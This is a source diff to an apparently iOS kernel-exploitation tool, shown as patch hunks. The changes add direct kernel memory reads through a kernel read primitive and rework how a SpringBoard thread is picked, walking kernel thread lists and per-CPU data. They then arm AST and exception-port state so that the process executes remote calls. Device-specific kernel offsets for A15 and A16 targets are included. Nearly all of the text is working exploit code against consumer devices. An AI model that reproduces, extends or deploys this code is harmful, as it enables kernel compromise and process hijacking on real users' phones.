@@ -125,10 +125,11 @@ static BOOL RCIsOldKernelVALayout(void) {
         target == KRWDuoRemoteCallTarget24B156A13;
 }
 /* iPhone14,2 (A15) and iPhone15,4 / iPhone15,5 (A16) share the 24A446
- * thread layout (ROP/JOP keys at 0x1c8/0x1d0, thread state at 0x1f0), so the
- * RemoteCall tuning that was validated on A15 applies to the A16 targets as
- * well.  H18Phone16 deliberately stays out of this helper: it has not been
- * validated on those machines. */
+ * thread layout (ROP/JOP keys at 0x1c8/0x1d0; the old thread state slot at
+ * 0x1f0 is not valid on iOS 27 and is never read), so the RemoteCall tuning
+ * that was validated on A15 applies to the A16 targets as well.  H18Phone16
+ * deliberately stays out of this helper: it has not been validated on those
+ * machines. */
 static BOOL RCIsA15OrA16Target(void) {
     KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
     return target == KRWDuoRemoteCallTarget24A446A15 ||
@@ -743,6 +744,39 @@ static BOOL RCReadPointer(uint64_t address, uint64_t *value,
                           NSError **error, NSString *label) {
     uint64_t raw = 0;
     if (!RCRead64(address, &raw, error, label)) return NO;
+    uint64_t resolved = RCPointerForAccess(raw);
+    if (!RCIsKernelPointer(resolved)) {
+        if (error) *error = RCError(20, [NSString stringWithFormat:
+            @"%@ contained invalid pointer 0x%016llx", label, raw]);
+        return NO;
+    }
+    *value = resolved;
+    return YES;
+}
+
+/* Direct controller-side kernel reads for the window between TRO helper
+ * completion and the post-wake trigger.  The worker service thread is parked
+ * in its trigger wait during that window, so the socket read path (RCRead)
+ * would deadlock; the controller's own bulk session is free because the
+ * worker ended its session before it published PostWakeArmed. */
+static BOOL RCDirectKRead64(uint64_t address, uint64_t *value,
+                            NSError **error, NSString *label) {
+    uint64_t result = 0;
+    int status = krw_kreadbuf(address, &result, sizeof(result));
+    if (status == KRWStatusOK) {
+        if (value) *value = result;
+        return YES;
+    }
+    if (error) *error = RCError(status, [NSString stringWithFormat:
+        @"%@ direct read at 0x%016llx failed: %@", label, address,
+        krw_last_error().length ? krw_last_error() : @"unknown error"]);
+    return NO;
+}
+
+static BOOL RCDirectKReadPointer(uint64_t address, uint64_t *value,
+                                 NSError **error, NSString *label) {
+    uint64_t raw = 0;
+    if (!RCDirectKRead64(address, &raw, error, label)) return NO;
     uint64_t resolved = RCPointerForAccess(raw);
     if (!RCIsKernelPointer(resolved)) {
         if (error) *error = RCError(20, [NSString stringWithFormat:
@@ -7071,9 +7105,66 @@ static BOOL RCSetExceptionPortWithTRODance(
                 workerResult.phase, workerResult.flags);
             goto cleanup;
         }
-        if (postWake &&
-            !RCDuoWorkerIOTROTrigger(gRCDuoWorkerIO, error)) {
-            goto cleanup;
+        if (postWake) {
+            // The exception action is live and the helper has returned. Before
+            // the worker arms AST_GUARD, re-read the two words whose live
+            // value matters at delivery time: the target's AST qword and, if
+            // the target is currently active on a CPU, that CPU's pending AST
+            // qword. Other threads may have raised AST bits since the
+            // discovery snapshot, in which case a max-store of the snapshot
+            // value would be skipped as "not greater"; and a raw store to
+            // thread->ast is invisible to a thread that never switches out,
+            // so it must also land in cpu_pending_ast for return_to_user to
+            // take AST_MACH_EXCEPTION. The worker thread is parked in its
+            // trigger wait and cannot serve a socket read, so these few reads
+            // use the controller's own bulk session directly.
+            uint64_t triggerAddress = postWake->triggerAddress;
+            uint64_t triggerValue = postWake->triggerValue;
+            uint64_t auxAddress = 0, auxValue = 0;
+            uint64_t pendingASTBit = (uint64_t)RCASTGuard <<
+                ((o->cpu_pending_ast & 7U) * 8U);
+            uint64_t astBit = (uint64_t)RCASTGuard <<
+                ((o->thread_ast & 7U) * 8U);
+            int recheckStatus = krw_kread_bulk_session_is_active() ?
+                KRWStatusOK : krw_kread_bulk_session_begin();
+            if (recheckStatus != KRWStatusOK) {
+                RCLog(logger,
+                      @"RC DUO IO phase=trigger-recheck state=no-session status=%d fallback=plan trigger=0x%016llx aux=0",
+                      recheckStatus, triggerValue);
+            } else {
+                uint64_t liveAST = 0, cpu = 0, active = 0, pending = 0;
+                NSError *recheckError = nil;
+                BOOL astOK = RCDirectKRead64(triggerAddress, &liveAST,
+                                             &recheckError,
+                                             @"post-tro target AST word");
+                if (astOK) triggerValue = liveAST | astBit;
+                BOOL activeOnCpu = RCDirectKReadPointer(
+                        targetThread + o->thread_machine_cpu_data, &cpu,
+                        &recheckError, @"post-tro target cpu_data") &&
+                    RCDirectKReadPointer(cpu + o->cpu_active_thread, &active,
+                                         &recheckError,
+                                         @"post-tro cpu active thread") &&
+                    active == targetThread;
+                uint64_t pendingAddress =
+                    (cpu + o->cpu_pending_ast) & ~(uint64_t)7U;
+                if (activeOnCpu &&
+                    RCDirectKRead64(pendingAddress, &pending, &recheckError,
+                                    @"post-tro cpu pending AST")) {
+                    auxAddress = pendingAddress;
+                    auxValue = pending | pendingASTBit;
+                }
+                int endStatus = krw_kread_bulk_session_end();
+                RCLog(logger,
+                      @"RC DUO IO phase=trigger-recheck ast_ok=%d live_ast=0x%016llx trigger=0x%016llx active_on_cpu=%d cpu=0x%016llx active=0x%016llx pending_addr=0x%016llx aux=0x%016llx session_end=%d",
+                      astOK, liveAST, triggerValue, activeOnCpu, cpu,
+                      active, auxAddress, auxValue, endStatus);
+                if (!astOK && error && !*error) *error = recheckError;
+            }
+            if (!RCDuoWorkerIOTROTrigger(gRCDuoWorkerIO, triggerAddress,
+                                         triggerValue, auxAddress, auxValue,
+                                         error)) {
+                goto cleanup;
+            }
         }
         RCLog(logger,
             @"RC DUO ARM COMPLETE helper_result=0x0 mode=queued-worker wait_ms=%u post_wake_triggered=%d",
@@ -10884,45 +10975,76 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             goto cleanup;
         }
         if (RCIsA15OrA16Target()) {
-            // The second list thread can be blocked in an indefinite kernel
-            // wait, so AST_GUARD is never consumed and the first-exception
-            // wait times out. Prefer a runnable non-main thread.  The state
-            // word at thread+0x1f0 is shared by the A15 and A16 24A446
-            // layouts.
+            // The second list thread can be parked in an indefinite kernel
+            // wait, so an AST armed on it is never consumed and the
+            // first-exception wait times out. iOS 27 has no usable thread
+            // state word at thread+0x1f0 (stack_handoff clears
+            // machine.kstackptr on switch-out, and the old state slot reads
+            // garbage), so select by live CPU ownership instead: prefer the
+            // non-main thread that is active on a CPU
+            // (thread->machine.CpuDatap->active_thread == thread), then one
+            // that still holds a kernel stack pointer, then the second list
+            // thread. Every visited thread is logged for the DIAG echo.
             uint64_t listHead = targetTask + o->task_threads;
             uint64_t cur = firstThread;
             uint64_t prev = listHead;
-            uint64_t nonMainRunnable = 0, nonMainRunnablePrev = 0;
-            uint64_t nonMainInterruptible = 0, nonMainInterruptiblePrev = 0;
+            uint64_t nonMainActive = 0, nonMainActivePrev = 0;
+            uint64_t nonMainStack = 0, nonMainStackPrev = 0;
             for (unsigned index = 0; index < 64 && cur; ++index) {
-                uint32_t tstate = 0;
-                uint64_t topts = 0;
+                uint64_t topts = 0, cpuRaw = 0, activeRaw = 0, kstackRaw = 0;
+                uint64_t cpu = 0, active = 0, kstack = 0;
                 NSError *scanError = nil;
-                if (!RCRead32(cur + 0x1f0, &tstate, &scanError,
-                              @"SpringBoard thread state") ||
-                    !RCRead64(cur + o->thread_options, &topts, &scanError,
-                              @"SpringBoard thread options")) {
-                    break;
+                BOOL eligible = NO, activeOnCpu = NO, kstackLive = NO;
+                if (RCRead64(cur + o->thread_options, &topts, &scanError,
+                             @"SpringBoard thread options")) {
+                    eligible = index != 0 &&
+                        (topts & RCThreadInMachException) == 0;
+                }
+                if (eligible) {
+                    if (RCRead64(cur + o->thread_machine_cpu_data, &cpuRaw,
+                                 &scanError,
+                                 @"SpringBoard thread cpu_data")) {
+                        uint64_t resolvedCPU = RCPointerForAccess(cpuRaw);
+                        cpu = RCIsKernelPointer(resolvedCPU) ?
+                            resolvedCPU : cpuRaw;
+                        if (RCIsKernelPointer(resolvedCPU)) {
+                            if (RCRead64(cpu + o->cpu_active_thread,
+                                         &activeRaw, &scanError,
+                                         @"SpringBoard cpu active thread")) {
+                                uint64_t resolvedActive =
+                                    RCPointerForAccess(activeRaw);
+                                if (RCIsKernelPointer(resolvedActive)) {
+                                    active = resolvedActive;
+                                    activeOnCpu = resolvedActive == cur;
+                                } else {
+                                    active = activeRaw;
+                                }
+                            }
+                        } else {
+                            cpu = cpuRaw;
+                        }
+                    }
+                    if (RCRead64(cur + o->thread_machine_kstackptr,
+                                 &kstackRaw, &scanError,
+                                 @"SpringBoard thread kstackptr")) {
+                        uint64_t resolvedKstack =
+                            RCPointerForAccess(kstackRaw);
+                        kstack = resolvedKstack;
+                        kstackLive = RCIsKernelPointer(resolvedKstack);
+                    }
                 }
                 RCLog(logger,
-                      @"RC DUO TARGET_SCAN idx=%u thread=0x%016llx state=0x%x options=0x%016llx",
-                      index, cur, tstate, topts);
-                BOOL blocked = (tstate & (0x01U | 0x02U | 0x08U |
-                                          0x10U | 0x20U | 0x80U)) != 0;
-                BOOL unusable = (tstate & (0x02U | 0x08U |
-                                            0x10U | 0x20U | 0x80U)) != 0;
-                BOOL runnable = (tstate & 0x04U) != 0 && !blocked &&
-                    (topts & RCThreadInMachException) == 0;
-                if (index != 0 && (topts & RCThreadInMachException) == 0) {
-                    if (runnable && !nonMainRunnable) {
-                        nonMainRunnable = cur;
-                        nonMainRunnablePrev = prev;
-                        break;
-                    }
-                    if (!unusable && !nonMainInterruptible) {
-                        nonMainInterruptible = cur;
-                        nonMainInterruptiblePrev = prev;
-                    }
+                      @"RC DUO TARGET_SCAN idx=%u thread=0x%016llx options=0x%016llx cpu=0x%016llx active=0x%016llx kstack=0x%016llx active_on_cpu=%d kstack_live=%d",
+                      index, cur, topts, cpu, active, kstack, activeOnCpu,
+                      kstackLive);
+                if (activeOnCpu && !nonMainActive) {
+                    nonMainActive = cur;
+                    nonMainActivePrev = prev;
+                    break;
+                }
+                if (kstackLive && !nonMainStack) {
+                    nonMainStack = cur;
+                    nonMainStackPrev = prev;
                 }
                 uint64_t next = 0;
                 if (!RCReadPointer(cur + o->thread_task_threads, &next,
@@ -10933,20 +11055,20 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                 prev = cur;
                 cur = next;
             }
-            if (nonMainRunnable) {
-                targetThread = nonMainRunnable;
-                targetExpectedPrev = nonMainRunnablePrev;
-            } else if (nonMainInterruptible) {
-                targetThread = nonMainInterruptible;
-                targetExpectedPrev = nonMainInterruptiblePrev;
+            if (nonMainActive) {
+                targetThread = nonMainActive;
+                targetExpectedPrev = nonMainActivePrev;
+            } else if (nonMainStack) {
+                targetThread = nonMainStack;
+                targetExpectedPrev = nonMainStackPrev;
             } else {
                 targetThread = secondThread;
                 targetExpectedPrev = firstThread;
             }
             RCLog(logger,
-                  @"RC DUO TARGET_PICK thread=0x%016llx prev=0x%016llx main=0x%016llx runnable_nonmain=%d interruptible_nonmain=%d",
+                  @"RC DUO TARGET_PICK thread=0x%016llx prev=0x%016llx main=0x%016llx active_nonmain=%d kstack_nonmain=%d",
                   targetThread, targetExpectedPrev, firstThread,
-                  nonMainRunnable != 0, nonMainInterruptible != 0);
+                  nonMainActive != 0, nonMainStack != 0);
         } else {
             targetThread = secondThread;
             targetExpectedPrev = firstThread;
